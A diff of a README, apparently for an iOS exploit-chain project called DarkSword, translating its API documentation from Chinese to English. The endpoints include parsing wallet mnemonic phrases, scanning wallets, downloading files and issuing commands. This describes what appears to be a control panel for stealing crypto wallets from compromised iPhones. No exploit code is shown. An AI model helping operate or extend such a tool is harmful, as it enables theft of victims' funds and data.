-| GET | `/api/wallets/{id}/download` | 下载文件 |
-| GET | `/api/wallets/mnemonic/{id}` | 解析助记词 |
-| POST | `/api/wallets/scan` | 扫描钱包 |
-| DELETE | `/api/wallets/{id}` | 删除数据 |
+| GET | `/api/wallets/types` | Get wallet types |
+| GET | `/api/wallets` | Get wallets data |
+| GET | `/api/wallets/stats` | Statistics |
+| GET | `/api/wallets/{id}` | Wallet details |
+| GET | `/api/wallets/{id}/download` | Download file |
+| GET | `/api/wallets/mnemonic/{id}` | Parse mnemonic phrase |
+| POST | `/api/wallets/scan` | Scan wallets |
+| DELETE | `/api/wallets/{id}` | Delete data |
 
-### 命令接口
-| 方法 | 路径 | 说明 |
+### Commands
+| Method | Path | Description |
 |-----|------|------|
-| POST | `/api/commands` | 创建命令 |
-| GET | `/api/commands` | 获取命令列表 |
-| POST | `/api/commands/{id}/retry` | 重试命令 |
-| DELETE | `/api/commands/{id}` | 删除命令 |
+| POST | `/api/commands` | Create command |
+| GET | `/api/commands` | Get commands list |
+| POST | `/api/commands/{id}/retry` | Retry command |
+| DELETE | `/api/commands/{id}` | Delete command |
 
-### 设置接口
-| 方法 | 路径 | 说明 |
+### Settings
+| Method | Path | Description |
 |-----|------|------|
-| GET | `/api/settings` | 获取设置 |
-| PUT | `/api/settings` | 更新设置 |
+| GET | `/api/settings` | Get settings |
+| PUT | `/api/settings` | Update settings |
 
-### 审计接口
-| 方法 | 路径 | 说明 |
+### Audit
+| Method | Path | Description |
 |-----|------|------|
-| GET | `/api/audit` | 获取审计日志 |
+| GET | `/api/audit` | Get audit logs |
 
-### 通知接口
-| 方法 | 路径 | 说明 |
+### Notifications
+| Method | Path | Description |
 |-----|------|------|
-| GET | `/api/notifications` | 获取通知列表 |
-| PUT | `/api/notifications/{id}` | 标记已读 |
+| GET | `/api/notifications` | Get notifications list |
+| PUT | `/api/notifications/{id}` | Mark as read |
 
-## 支持的iOS版本
+## Supported iOS Versions
 
 - iOS 18.4
 - iOS 18.5
@@ -575,12 +577,12 @@ DarkSword/
 - iOS 18.6.2
 - iOS 18.7
 
-## 参考资料
+## References
 
 - [Google Threat Intelligence - DarkSword iOS Exploit Chain](https://cloud.google.com/blog/topics/threat-intelligence/darksword-ios-exploit-chain)
 - [DarkSword-RCE GitHub](https://github.com/htimesnine/DarkSword-RCE)
 - [darksword-kexploit GitHub](https://github.com/opa334/darksword-kexploit)
 
-## 许可证
+## License
 
-MIT License - 仅用于教育和授权安全测试目的。
+MIT License - For educational and authorized security testing purposes only.
